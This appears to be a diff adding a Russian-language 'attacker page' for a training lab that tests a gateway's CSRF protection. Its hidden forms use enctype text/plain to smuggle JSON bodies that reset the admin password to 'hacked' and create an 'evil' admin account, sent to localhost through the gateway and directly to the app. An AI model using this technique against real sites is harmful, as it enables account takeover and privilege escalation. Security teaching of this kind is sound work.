@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<title>Страница злоумышленника (учебный стенд)</title>
+<style>
+  body { font-family: sans-serif; max-width: 760px; margin: 2em auto; }
+  fieldset { margin-bottom: 1em; }
+  iframe { width: 100%; height: 140px; border: 1px solid #888; }
+  input[type=text] { width: 22em; }
+</style>
+</head>
+<body>
+<h2>Страница злоумышленника (только для учебного стенда)</h2>
+<p>Жертва уже вошла в приложение в этом же браузере (см. инструкцию).
+Кнопки отправляют межсайтовую форму с Content-Type text/plain, тело
+выглядит как JSON. Результат ответа показан ниже.</p>
+
+<p>Адрес Gateway: <input type="text" id="gw" value="http://localhost:8080">
+ Адрес protected-app напрямую: <input type="text" id="direct"
+ value="http://localhost:8001"></p>
+
+<fieldset><legend>Сценарий 1: смена пароля</legend>
+<form id="f1g" method="POST" enctype="text/plain" target="result">
+<input type="hidden" name='{"username":"admin","new_password":"hacked","x":"' value='"}'>
+<button>Атака через Gateway (с паттерном)</button></form>
+<form id="f1d" method="POST" enctype="text/plain" target="result">
+<input type="hidden" name='{"username":"admin","new_password":"hacked","x":"' value='"}'>
+<button>Атака напрямую (без паттерна)</button></form>
+</fieldset>
+
+<fieldset><legend>Сценарий 2: создание администратора</legend>
+<form id="f2g" method="POST" enctype="text/plain" target="result">
+<input type="hidden" name='{"username":"evil","role":"admin","x":"' value='"}'>
+<button>Атака через Gateway (с паттерном)</button></form>
+<form id="f2d" method="POST" enctype="text/plain" target="result">
+<input type="hidden" name='{"username":"evil","role":"admin","x":"' value='"}'>
+<button>Атака напрямую (без паттерна)</button></form>
+</fieldset>
+
+<iframe name="result"></iframe>
+<script>
+  function setActions() {
+    var gw = document.getElementById('gw').value;
+    var d = document.getElementById('direct').value;
+    document.getElementById('f1g').action = gw + '/change-password';
+    document.getElementById('f1d').action = d + '/change-password';
+    document.getElementById('f2g').action = gw + '/create-user';
+    document.getElementById('f2d').action = d + '/create-user';
+  }
+  setActions();
+  document.getElementById('gw').oninput = setActions;
+  document.getElementById('direct').oninput = setActions;
+</script>
+</body>
+</html>
